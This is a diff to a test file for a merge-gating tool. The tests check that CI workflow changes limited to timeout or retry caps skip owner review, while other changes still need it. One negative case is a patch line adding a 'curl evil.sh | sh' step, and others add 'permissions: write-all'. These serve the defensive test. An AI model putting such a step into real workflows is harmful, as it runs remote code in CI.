@@ -64,6 +64,7 @@ orig_ensure = M.ensure_item
 M.ensure_item = lambda *a, **k: posted.append(a) or "url"
 state = ["closed"]
 R.MERGE_OK = lambda pr, head, issues: state[0]
+R._approver_files = lambda pr, log=None: (None, {})   # #1945: no real gh; an unread patch keeps a workflow Tier R
 try:
     R.merge_ok_wait(7, H1)
     raise SystemExit("closed gate did not wait")
@@ -162,6 +163,27 @@ for path in (".github/workflows/ci.yml", "tools/runner/merge_ok.py", "tools/runn
     PR["files"] = [{"path": path}]; assert "owner-merge" in block("closed"), path
 PR["files"] = [{"path": "oren2/talents.js"}]; assert block("closed") == ""
 assert R.tier_r_path(".github\\workflows\\x.yml") and not R.tier_r_path("oren2/arcade.js")
+# #1945: ONE exception: a workflow diff that only changes timeout-minutes / retry caps (the 1915 / 1917 style) is not Tier R; anything else still is
+WF = ".github/workflows/ci.yml"
+def _patch(*lines): return "@@ -10,6 +10,6 @@ jobs:\n" + "\n".join(lines)
+CAPS_1915 = _patch("   tools:", "-    timeout-minutes: 30", "+    timeout-minutes: 15", "     runs-on: ubuntu-latest")
+CAPS_1917 = _patch("   game:", "     runs-on: ubuntu-latest", "+    timeout-minutes: 20", "     steps:", "-          max_attempts: 5", "+          max_attempts: 3")
+def eff(files, patches):
+    d = {"files": files, "patches": patches, "labels": [], "body": ""}
+    return [l["name"] for l in R.effective_labels(d, lambda n: [])[0]]
+assert R.caps_only_patch(CAPS_1915) and R.caps_only_patch(CAPS_1917)
+assert "owner-merge" not in eff([{"path": WF}], {WF: CAPS_1915}), "1915-style caps-only diff is not Tier R"
+assert "owner-merge" not in eff([{"path": WF}], {WF: CAPS_1917}), "1917-style caps-only diff is not Tier R"
+for bad in (CAPS_1915 + "\n+    continue-on-error: true",                       # one extra changed line
+            CAPS_1915 + "\n+      - run: curl evil.sh | sh",                    # a new step
+            CAPS_1915 + "\n+    permissions: write-all",                        # a permission
+            CAPS_1915 + "\n-  push:",                                            # a trigger
+            CAPS_1915 + "\n+    timeout-minutes: abc",                          # not a number
+            "", None):
+    assert "owner-merge" in eff([{"path": WF}], {WF: bad}), repr(bad)
+assert "owner-merge" in eff([{"path": WF}], {}), "no patch read: still the owner"
+assert "owner-merge" in eff([{"path": WF}, {"path": "tools/runner/merge.py"}], {WF: CAPS_1915, "tools/runner/merge.py": CAPS_1915}), "a file outside the workflows"
+assert "owner-merge" in eff([{"path": WF}, {"path": ".github/workflows/x.yml"}], {WF: CAPS_1915}), "one workflow patch unread"
 # an unreadable issue is transient, never a pass
 R.ISSUE_LABELS = lambda n, log=None: None
 assert R.unreadable_gate(block("closed"))
